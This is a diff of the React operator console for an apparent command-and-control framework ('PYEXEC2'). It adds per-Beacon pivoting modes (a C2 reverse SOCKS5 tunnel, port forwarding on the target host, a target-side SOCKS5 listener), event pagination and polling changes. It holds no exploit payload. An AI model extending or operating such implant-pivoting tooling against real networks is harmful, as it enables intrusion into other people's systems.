+  if (!form) return <div className="page"><div className="empty">正在加载代理管理配置…</div>{tunnelStatus && <Banner text={tunnelStatus.message} tone={tunnelStatus.tone || 'info'} />}{msg && <Banner text={msg} />}</div>
   const exampleHost = String(form.socks_public_host || '').trim() || String(state?.socks?.public_host_resolved || '').trim() || 'SERVER_IP'
   const examplePort = String(form.socks_port || state?.socks?.port || 1080).trim() || '1080'
   const exampleUser = String(form.socks_username || 'socks')
@@ -6581,6 +6902,7 @@ function ProxyManagerPage() {
   ].join('\n')
   return <div className="page proxy-manager-page">
     <header className="page-head"><div><div className="eyebrow">REVERSE MULTIPLEX SOCKS5 / PROXY MANAGER</div><h1>代理管理<span>_</span></h1><p>管理 SOCKS5 客户端监听、Beacon 反向隧道端口、认证与来源 IP 白名单，以及活跃连接与目标 Beacon 路由。</p></div><div className="quick-buttons"><button className="ghost" onClick={load}>刷新</button><button className="ghost" onClick={() => saveConfig(false)} disabled={busy}>保存配置</button><button className="primary" onClick={() => saveConfig(true)} disabled={busy}>保存并启动</button><button className="ghost danger" onClick={stopProxy} disabled={busy || !state?.running}>停止代理</button></div></header>
+    {tunnelStatus && <Banner text={tunnelStatus.message} tone={tunnelStatus.tone || 'info'} />}
     {msg && <Banner text={msg} />}
     <Panel title="运行状态" eyebrow="PROXY GATEWAY" right={<span className="micro">{configDirty ? '配置未保存' : (state?.running ? 'RUNNING' : 'STOPPED')}</span>}>
       <div className="proxy-status-grid">
@@ -6589,7 +6911,7 @@ function ProxyManagerPage() {
         <div className="proxy-stat"><span>反向隧道</span><strong>{metrics.active_tunnels || 0}</strong><small>已连接 Beacon {metrics.connected_beacons || 0}</small></div>
         <div className="proxy-stat"><span>流量</span><strong>{formatTransferBytes(metrics.bytes_up)} / {formatTransferBytes(metrics.bytes_down)}</strong><small>上行 / 下行</small></div>
       </div>
-      <div className="hint">可为下方每个在线 Beacon 点击“启动隧道”创建 socks 长任务，等价于在终端执行 <code>socks start</code>；点击“停止隧道”或执行 <code>socks stop</code> 可停止该 Beacon 的隧道。</div>
+      <div className="hint">每个在线 Beacon 的代理模式与隧道启停统一在“模式配置”中管理：进入后选择“C2 反向隧道”即可启动或停止该 Beacon 的 socks 长任务，等价于在终端执行 <code>socks start</code> / <code>socks stop</code>。普通列表不再单独提供隧道启停按钮。</div>
     </Panel>
     <div className="file-section-gap" />
     <div className="proxy-config-grid">
@@ -6627,7 +6949,7 @@ function ProxyManagerPage() {
           <label>单隧道最大 Stream 数<input type="number" min="1" max="4096" value={form.max_streams_per_tunnel} onChange={e => edit({ max_streams_per_tunnel: e.target.value })} /></label>
           <label>心跳间隔（秒）<input type="number" min="2" max="300" value={form.heartbeat_seconds} onChange={e => edit({ heartbeat_seconds: e.target.value })} /></label>
           <label>握手超时（秒）<input type="number" min="1" max="60" value={form.handshake_timeout_seconds} onChange={e => edit({ handshake_timeout_seconds: e.target.value })} /></label>
-          <label>流窗口大小（字节）<input type="number" min="16384" max="4194304" value={form.stream_window_bytes} onChange={e => edit({ stream_window_bytes: e.target.value })} /></label>
+          <label>流窗口大小（字节，默认 2 MiB；高延迟链路建议 2–4 MiB）<input type="number" min="16384" max="16777216" value={form.stream_window_bytes} onChange={e => edit({ stream_window_bytes: e.target.value })} /></label>
           <label>目标连接超时（秒）<input type="number" min="1" max="120" value={form.connect_timeout_seconds} onChange={e => edit({ connect_timeout_seconds: e.target.value })} /></label>
           <label className="checkbox-line"><input type="checkbox" checked={Boolean(form.tunnel_tls_enabled)} onChange={e => edit({ tunnel_tls_enabled: e.target.checked })} /> 启用隧道 TLS（使用 config/server.crt + server.key，Beacon 校验 ca.crt）</label>
           <label className="proxy-allowlist">允许的 Beacon 来源 IP / CIDR<textarea rows={3} value={form.tunnel_allowlist} onChange={e => edit({ tunnel_allowlist: e.target.value })} placeholder="每行一个 CIDR，或 * 表示全部允许" /></label>
@@ -6655,9 +6977,6 @@ function ProxyManagerPage() {
       <div className="table proxy-table">
         <div className="tr th"><span>Beacon</span><span>状态</span><span>隧道</span><span>活跃连接</span><span>流量（入/出）</span><span>长任务</span><span>操作</span></div>
         {proxyBeacons.map(item => {
-          const tunnelRunning = Boolean(item.connected || Number(item.tunnels || 0) > 0)
-          const startDisabled = busy || !state?.running || !item.online || tunnelRunning
-          const startTitle = !state?.running ? '请先启动代理' : (!item.online ? 'Beacon 不在线' : (tunnelRunning ? '隧道运行中' : '启动该 Beacon 的 SOCKS 反向隧道'))
           const isDefaultBeacon = !showStashed && form.routing_mode === 'fixed' && form.default_beacon_id === item.id
           return <div className={`tr ${isDefaultBeacon ? 'default-beacon' : ''}`} key={item.id}>
             <span>
@@ -6671,8 +6990,7 @@ function ProxyManagerPage() {
             <span className="mono">{formatTransferBytes(item.bytes_in)} / {formatTransferBytes(item.bytes_out)}</span>
             <span className="mono">{item.task_status || (item.task_id ? '—' : '未启动')}</span>
             <span className="quick-buttons">
-              {!showStashed && <button className="link" onClick={() => startBeaconTunnel(item.id)} disabled={startDisabled} title={startTitle}>启动隧道</button>}
-              <button className="link danger" onClick={() => stopBeaconTunnel(item.id)} disabled={!item.task_id && !item.tunnels}>停止隧道</button>
+              <button className="link" onClick={() => openModeConfig(item)}>模式配置</button>
               {!showStashed && <button className="link" onClick={() => selectRouting('fixed', item.id)} disabled={busy || !item.online}>设为默认</button>}
               <button className="link" onClick={() => closeConnectionsFor(item.id)} disabled={!item.active_connections}>断开连接</button>
               {showStashed
@@ -6681,7 +6999,7 @@ function ProxyManagerPage() {
             </span>
           </div>
         })}
-        {!proxyBeacons.length && <div className="empty">{showStashed ? (groupFilter !== 'all' ? '当前分组没有已收纳的 Beacon。' : '收纳区为空。') : (groupFilter !== 'all' ? '当前分组没有可显示的 Beacon。' : '暂无可显示的 Beacon。请确认 Beacon 在线且未被收纳，然后点击“启动隧道”或执行 socks start。')}</div>}
+        {!proxyBeacons.length && <div className="empty">{showStashed ? (groupFilter !== 'all' ? '当前分组没有已收纳的 Beacon。' : '收纳区为空。') : (groupFilter !== 'all' ? '当前分组没有可显示的 Beacon。' : '暂无可显示的 Beacon。请确认 Beacon 在线且未被收纳，然后点击该 Beacon 的“模式配置”启动 C2 反向隧道，或在终端执行 socks start。')}</div>}
       </div>
     </Panel>
     <div className="file-section-gap" />
@@ -6694,8 +7012,101 @@ function ProxyManagerPage() {
     </Panel>
     <div className="file-section-gap" />
     <Panel title="代理事件" eyebrow="PROXY EVENTS" right={<div className="quick-buttons"><span className="micro">{events.length} EVENTS</span><button className="ghost danger" onClick={clearProxyEvents} disabled={busy || !events.length} title="仅清空代理事件列表，不影响 Beacon 隧道和活跃连接">一键清空</button></div>}>
-      <div className="proxy-event-list">{events.slice().reverse().map((item, index) => <div className="proxy-event-row" key={`${item.time || ''}-${index}`}><span className={`proxy-event-level ${item.level || 'info'}`}>{String(item.level || 'info').toUpperCase()}</span><span className="mono">{String(item.time || '').slice(11, 19)}</span><strong>{item.event}</strong><span className="mono">{JSON.stringify(Object.fromEntries(Object.entries(item).filter(([key]) => !['time', 'level', 'event'].includes(key))))}</span></div>)}{!events.length && <div className="empty">暂无代理事件。</div>}</div>
+      <div className="proxy-event-list">{pagedEvents.map((item, index) => <div className="proxy-event-row" key={`${item.time || ''}-${index}`}><span className={`proxy-event-level ${item.level || 'info'}`}>{String(item.level || 'info').toUpperCase()}</span><span className="mono">{String(item.time || '').slice(11, 19)}</span><strong>{item.event}</strong><span className="mono">{JSON.stringify(Object.fromEntries(Object.entries(item).filter(([key]) => !['time', 'level', 'event'].includes(key))))}</span></div>)}{!events.length && <div className="empty">暂无代理事件。</div>}</div>
+      <ListPagination
+        className="proxy-event-pagination"
+        currentPage={eventCurrentPage}
+        pageCount={eventPageCount}
+        pageSize={eventPageSize}
+        onPageSizeChange={setEventPageSize}
+        pageInput={eventPageInput}
+        onPageInputChange={setEventPageInput}
+        onJump={jumpEventPage}
+        onPageChange={setEventPage}
+        summary={<>第 <strong>{eventCurrentPage}</strong> / {eventPageCount} 页 · 共 {events.length} 条 · 本页 {pagedEvents.length} 条</>}
+      />
     </Panel>
+    {modeBeaconId && <div className="modal-back" onClick={closeModeConfig}>
+      <div className="modal proxy-mode-modal" onClick={e => e.stopPropagation()}>
+        <div className="modal-head">
+          <div>
+            <div className="eyebrow">BEACON PROXY MODES</div>
+            <h2>代理模式配置</h2>
+            <p className="micro">{modeBeaconLive ? `${modeBeaconLive.hostname || modeBeaconLive.id} · ${modeBeaconLive.id} · ${modeBeaconLive.platform} · ${modeBeaconLive.online ? 'ONLINE' : 'OFFLINE'}` : `${modeBeaconId} · 当前不在普通列表中`}</p>
+          </div>
+          <button className="ghost" onClick={closeModeConfig} disabled={modeBusy}>关闭</button>
+        </div>
+        <div className="proxy-mode-tabs">
+          <button className={modeTab === 'tunnel' ? 'active' : ''} onClick={() => openModeTab('tunnel')} disabled={modeBusy}>C2 反向隧道</button>
+          <button className={modeTab === 'portfwd' ? 'active' : ''} onClick={() => openModeTab('portfwd')} disabled={modeBusy}>目标端口转发</button>
+          <button className={modeTab === 'socksd' ? 'active' : ''} onClick={() => openModeTab('socksd')} disabled={modeBusy}>目标 SOCKS 代理</button>
+        </div>
+        <div className="proxy-mode-body">
+          {!modeBeaconLive?.online && <Banner text="该 Beacon 当前不在线：可查看配置，但无法查询或启动目标侧监听服务。" tone="error" />}
+          {modeTab === 'tunnel' && <>
+            <div className="hint">C2 反向隧道：Beacon 主动连接本服务器的反向隧道端口，由服务器 SOCKS5 客户端监听统一出口。适用于操作端需要通过 C2 服务器代理进入目标网络的场景。</div>
+            <div className="proxy-status-grid proxy-mode-status">
+              <div className="proxy-stat"><span>Beacon 状态</span><strong>{modeBeaconLive?.online ? '在线' : '离线'}</strong><small>{modeBeaconLive?.hostname || modeBeaconLive?.id || '—'}</small></div>
+              <div className="proxy-stat"><span>C2 隧道数</span><strong>{modeBeaconLive?.tunnels || 0}</strong><small>{modeBeaconLive?.connected ? '已连接' : '未连接'}</small></div>
+              <div className="proxy-stat"><span>长任务状态</span><strong>{modeBeaconLive?.task_status || '未启动'}</strong><small>{modeBeaconLive?.task_id || '—'}</small></div>
+              <div className="proxy-stat"><span>服务器 SOCKS5</span><strong>{state?.running ? '运行中' : '已停止'}</strong><small>{state?.socks?.public_url || '—'}</small></div>
+            </div>
+            <div className="proxy-mode-actions">
+              {modeBeaconLive && (modeBeaconLive.connected || Number(modeBeaconLive.tunnels || 0) > 0)
+                ? <button className="ghost danger" onClick={async () => { await stopBeaconTunnel(modeBeaconId); setModeTone('success'); setModeMsg('已下发停止 C2 反向隧道请求') }} disabled={busy || modeBusy}>停止 C2 反向隧道</button>
+                : <button className="primary" onClick={async () => { await startBeaconTunnel(modeBeaconId); setModeTone('info'); setModeMsg('已下发启动 C2 反向隧道请求，请查看顶部隧道状态提示') }} disabled={busy || modeBusy || !state?.running || !modeBeaconLive?.online || (tunnelStatus?.phase === 'waiting' && tunnelStatus?.beaconId === modeBeaconId)}>启动 C2 反向隧道</button>}
+              <button className="ghost" onClick={() => { void load(); setModeTone('success'); setModeMsg('已刷新状态') }} disabled={modeBusy}>刷新状态</button>
+            </div>
+            <div className="hint">隧道就绪后，服务器 SOCKS5 入口为 <code>{state?.socks?.public_url || '—'}</code>；SOCKS5 用户名写成 <code>socks:&lt;BeaconID&gt;</code> 可让单条连接强制走该 Beacon。</div>
+          </>}
+          {modeTab === 'portfwd' && <>
+            <div className="hint">目标端口转发：在 Beacon 所在主机监听一个 TCP 端口，把进入该端口的流量转发到固定目标。例如监听 9000 转发到 <code>127.0.0.1:3389</code>，或监听 8080 转发到 <code>http://127.0.0.1:80</code>。</div>
+            <div className="proxy-mode-form">
+              <label>监听地址<input value={pfForm.listen_host} onChange={e => setPfForm(prev => ({ ...prev, listen_host: e.target.value }))} placeholder="0.0.0.0" /></label>
+              <label>监听端口<input type="number" min="1" max="65535" value={pfForm.port} onChange={e => setPfForm(prev => ({ ...prev, port: e.target.value }))} placeholder="例如 9000" /></label>
+              <label>转发目标<input value={pfForm.target} onChange={e => setPfForm(prev => ({ ...prev, target: e.target.value }))} placeholder="127.0.0.1:3389 或 http://127.0.0.1:8080" /></label>
+              <label>最大连接数<input type="number" min="1" max="4096" value={pfForm.max_connections} onChange={e => setPfForm(prev => ({ ...prev, max_connections: e.target.value }))} /></label>
+            </div>
+            <div className="proxy-mode-actions">
+              <button className="primary" onClick={startPortForward} disabled={modeBusy || !modeBeaconLive?.online}>{modeBusy ? '处理中…' : '启动端口转发'}</button>
+              <button className="ghost" onClick={queryPortForwardStatus} disabled={modeBusy || !modeBeaconLive?.online}>{modeBusy ? '查询中…' : (portForwardsLoaded ? '刷新状态' : '查看状态')}</button>
+            </div>
+            <div className="proxy-mode-list">
+              {portForwards.map(item => <div className="proxy-mode-item" key={item.forward_id}>
+                <div><strong className="mono">{item.listen_host}:{item.listen_port} → {item.target}</strong><small>ID {item.forward_id} · 活跃 {item.active || 0}/{item.max_connections || 0} · 累计 {item.accepted || 0} · 失败 {item.failed || 0} · 流量 {formatTransferBytes(item.bytes_up)} / {formatTransferBytes(item.bytes_down)}</small></div>
+                <button className="ghost danger" onClick={() => stopPortForward(item.forward_id)} disabled={modeBusy}>停止</button>
+              </div>)}
+              {!portForwards.length && <div className="empty">{portForwardsLoaded ? '当前没有目标端口转发监听。填写监听端口和目标后点击“启动端口转发”。' : '尚未查询目标端状态。打开或切换标签不会自动请求 Beacon；点击“查看状态”后才发起查询。'}</div>}
+            </div>
+          </>}
+          {modeTab === 'socksd' && <>
+            <div className="hint">目标 SOCKS 代理：直接在 Beacon 所在主机监听 SOCKS5 端口，客户端将该端口配置为 SOCKS5 代理即可。与 C2 反向隧道的区别是：本模式的监听端口开放在目标主机上，而不是 C2 服务器上。</div>
+            <div className="proxy-mode-form">
+              <label>监听地址<input value={socksdForm.listen_host} onChange={e => setSocksdForm(prev => ({ ...prev, listen_host: e.target.value }))} placeholder="0.0.0.0" /></label>
+              <label>监听端口<input type="number" min="1" max="65535" value={socksdForm.port} onChange={e => setSocksdForm(prev => ({ ...prev, port: e.target.value }))} placeholder="1080" /></label>
+              <label>用户名（可选）<input value={socksdForm.username} onChange={e => setSocksdForm(prev => ({ ...prev, username: e.target.value }))} placeholder="留空表示无认证" /></label>
+              <label>密码（可选）<input type="password" value={socksdForm.password} onChange={e => setSocksdForm(prev => ({ ...prev, password: e.target.value }))} placeholder="与用户名同时填写" /></label>
+              <label>最大连接数<input type="number" min="1" max="4096" value={socksdForm.max_connections} onChange={e => setSocksdForm(prev => ({ ...prev, max_connections: e.target.value }))} /></label>
+            </div>
+            <div className="proxy-mode-actions">
+              <button className="primary" onClick={startTargetSocks} disabled={modeBusy || !modeBeaconLive?.online}>{modeBusy ? '处理中…' : '启动目标 SOCKS5 代理'}</button>
+              <button className="ghost" onClick={querySocksServerStatus} disabled={modeBusy || !modeBeaconLive?.online}>{modeBusy ? '查询中…' : (socksServersLoaded ? '刷新状态' : '查看状态')}</button>
+            </div>
+            <div className="proxy-mode-list">
+              {socksServers.map(item => <div className="proxy-mode-item" key={item.server_id}>
+                <div><strong className="mono">{item.listen_host}:{item.listen_port} · SOCKS5</strong><small>ID {item.server_id} · {item.auth_required ? `认证用户 ${item.username || '—'}` : '无认证'} · 活跃 {item.active || 0}/{item.max_connections || 0} · 累计 {item.accepted || 0} · 失败 {item.failed || 0} · 流量 {formatTransferBytes(item.bytes_up)} / {formatTransferBytes(item.bytes_down)}</small></div>
+                <button className="ghost danger" onClick={() => stopTargetSocks(item.server_id)} disabled={modeBusy}>停止</button>
+              </div>)}
+              {!socksServers.length && <div className="empty">{socksServersLoaded ? '当前没有目标侧 SOCKS5 监听实例。填写监听端口（可选认证）后点击“启动目标 SOCKS5 代理”。' : '尚未查询目标端状态。打开或切换标签不会自动请求 Beacon；点击“查看状态”后才发起查询。'}</div>}
+            </div>
+          </>}
+        </div>
+        <div className="proxy-mode-footer">
+          {modeMsg && <Banner text={modeMsg} tone={modeTone} />}
+          <button className="ghost" onClick={closeModeConfig} disabled={modeBusy}>关闭</button>
+        </div>
+      </div>
+    </div>}
   </div>
 }
 
@@ -6778,9 +7189,10 @@ function AppInner() {
   const [approvals, setApprovals] = useState([])
   const [approvalSummary, setApprovalSummary] = useState({ pending: 0, total: 0 })
   const [groups, setGroups] = useState([])
+  const [defaultGroup, setDefaultGroup] = useState({ group_id: '', group: null })
   const [globalAuto, setGlobalAuto] = useState({ tasks: [] })
   const [plugins, setPlugins] = useState([])
-  const [selectedBeacon, setSelectedBeacon] = useState('')
+  const [selectedBeacon, setSelectedBeacon] = useState(() => { try { return localStorage.getItem(BEACON_LAST_VISITED_KEY) || '' } catch { return '' } })
   const [error, setError] = useState('')
   const [session, setSession] = useState(null)
   const [beaconAlerts, setBeaconAlerts] = useState([])
@@ -6850,6 +7262,7 @@ function AppInner() {
       setPlugins(snap.plugins || [])
       setApprovalSummary(snap.approvals || { pending: 0, total: 0 })
       setGroups(snap.groups || [])
+      setDefaultGroup(snap.default_group || { group_id: '', group: null })
       setGlobalAuto(snap.global_auto || { tasks: [] })
       processTransferEvents(snap.transfer_events || [])
       setError('')
@@ -6866,13 +7279,18 @@ function AppInner() {
     await Promise.all([refresh(), loadApprovals()])
   }, [refresh, loadApprovals])
 
+  // The global shell snapshot drives the top bar, Beacon online alerts,
+  // transfer alerts and approval badge.  Fleet pages need 1s freshness;
+  // unrelated pages only need periodic background freshness, so slow the
+  // global poll there instead of hammering ui.snapshot every second.
+  const shellRefreshIntervalMs = (page === 'overview' || page === 'beacon') ? 1000 : 5000
   useEffect(() => {
     refresh()
-    const id = setInterval(() => { if (isDocumentVisible()) refresh() }, 1000)
+    const id = setInterval(() => { if (isDocumentVisible()) refresh() }, shellRefreshIntervalMs)
     const onVisibility = () => { if (isDocumentVisible()) refresh() }
     document.addEventListener('visibilitychange', onVisibility)
     return () => { clearInterval(id); document.removeEventListener('visibilitychange', onVisibility) }
-  }, [refresh])
+  }, [refresh, shellRefreshIntervalMs])
   useEffect(() => {
     if (page !== 'approvals') return
     loadApprovals()
@@ -6888,13 +7306,14 @@ function AppInner() {
   }, [])
   const openBeacon = useCallback((id) => {
     setSelectedBeacon(id)
+    try { localStorage.setItem(BEACON_LAST_VISITED_KEY, id) } catch { /* localStorage may be unavailable */ }
     setMountedBeacons(prev => prev.has(id) ? prev : new Set(prev).add(id))
     setPage('beacon')
   }, [setPage])
   const goOverview = useCallback(() => setPage('overview'), [setPage])
   const openApprovals = useCallback(() => setPage('approvals'), [setPage])
   const pageElements = useMemo(() => ({
-    overview: <Overview status={status} beacons={beacons} groups={groups} globalAuto={globalAuto} taskSummary={taskSummary} listeners={listeners} approvalSummary={approvalSummary} openBeacon={openBeacon} refresh={refresh} />,
+    overview: <Overview status={status} beacons={beacons} groups={groups} globalAuto={globalAuto} defaultGroup={defaultGroup} taskSummary={taskSummary} listeners={listeners} approvalSummary={approvalSummary} openBeacon={openBeacon} activeBeaconId={selectedBeacon} refresh={refresh} />,
     deploy: <Deployment protocols={protocols} listeners={listeners} refresh={refresh} />,
     files: <FileManagerPage beacons={beacons} />,
     proxy: <ProxyManagerPage />,
@@ -6902,7 +7321,7 @@ function AppInner() {
     approvals: <Approvals approvals={approvals} status={status} refresh={refreshApprovals} />,
     'ai-guide': <AIGuide />,
     notebooks: <Notebooks />,
-  }), [status, beacons, groups, globalAuto, taskSummary, listeners, approvalSummary, openBeacon, refresh, protocols, plugins, approvals, refreshApprovals])
+  }), [status, beacons, groups, globalAuto, taskSummary, listeners, approvalSummary, openBeacon, selectedBeacon, refresh, protocols, plugins, approvals, refreshApprovals])
   const aiAgentElement = useMemo(() => <AIAgent onOpenApprovals={openApprovals} />, [openApprovals])
   const pageLabel = page === 'beacon' ? 'BEACON NODE' : page === 'deploy' ? 'DEPLOYMENT BAY' : page === 'files' ? 'FILE MANAGER' : page === 'proxy' ? 'PROXY MANAGER' : page === 'plugins' ? 'PLUGIN FORGE' : page === 'approvals' ? 'APPROVAL GATE' : page === 'ai-guide' ? 'AI INTEGRATION MANUAL' : page === 'ai-agent' ? 'BUILT-IN AI AGENT' : page === 'notebooks' ? 'LOCAL NOTEBOOK / DRAWING' : 'BEACON OVERVIEW'
   return <div className="app"><div className="ambient-grid" aria-hidden="true" /><div className="ambient-scan" aria-hidden="true" /><aside className="sidebar"><div className="brand"><div className="brand-mark"><span>P</span><i /></div><div className="brand-copy"><strong>PYEXEC2</strong><small>COMMAND MATRIX</small></div></div><div className="nav-label">OPERATIONS</div><nav>{NAV.map(([id, label, icon]) => <button key={id} className={page === id || (id === 'overview' && page === 'beacon') ? 'active' : ''} onClick={() => setPage(id)}><span>{icon}</span><em>{label}</em>{id === 'approvals' && pendingApprovalCount > 0 ? <b className="nav-badge" aria-label={`${pendingApprovalCount} 条待审批`}>{pendingApprovalCount > 99 ? '99+' : pendingApprovalCount}</b> : <i className="nav-pip" />}</button>)}</nav><div className="side-signal"><span /><span /><span /><span /><span /></div><div className="side-bottom"><div className="token-state"><span className="dot online" /> ENCRYPTED LINK</div><div className="side-role"><span>ROLE</span><strong>{session?.role || 'human'}</strong></div><div className="micro">server: {status?.workdir || '—'}</div><div className="micro">approval: {status?.approval_mode || '—'}</div></div></aside><main className="main"><header className="topbar"><div className="topbar-left"><span className="hex-dot" /><div><span className="eyebrow">SECURE CONTROL PLANE</span><strong>{pageLabel}</strong></div></div><div className="top-meta"><span className="meta-chip">{beacons.filter(b => b.status === 'online').length}/{beacons.length} <small>BEACONS</small></span><span className="meta-chip">{Number(taskSummary.total || 0)} <small>TASKS</small></span><span className="meta-chip">{plugins.length} <small>PLUGINS</small></span><span className="clock">{clock}</span></div></header>{error && <Banner text={error} tone="error" />}<div className="content-shell"><KeepAlivePane active={page === 'ai-agent'}>{aiAgentElement}</KeepAlivePane>{KEEP_ALIVE_PAGE_IDS.map(id => mountedPages.has(id) ? <KeepAlivePane key={id} active={page === id}>{pageElements[id]}</KeepAlivePane> : null)}{[...mountedBeacons].map(id => { const beaconItem = beacons.find(b => b.id === id) || { id, hostname: id, status: 'offline', platform: 'unknown', protocol: '—', username: '—', remote_ip: '—' }; return <KeepAlivePane key={`beacon:${id}`} active={page === 'beacon' && selectedBeacon === id}><BeaconConsole beacon={beaconItem} plugins={plugins} listeners={listeners} onBack={goOverview} /></KeepAlivePane> })}</div><footer className="annunciator"><span className="ann-lamp" /><span>SYS // NOMINAL</span><span>UPLINK {beacons.filter(b => b.status === 'online').length}/{beacons.length}</span><span>ROLE {session?.role || 'human'}</span><span>MODE {status?.approval_mode === 'per_action' ? 'PER ACTION' : 'ALL ALLOW'}</span><span className="ann-right">PYEXEC2 // COMMAND MATRIX</span></footer></main>
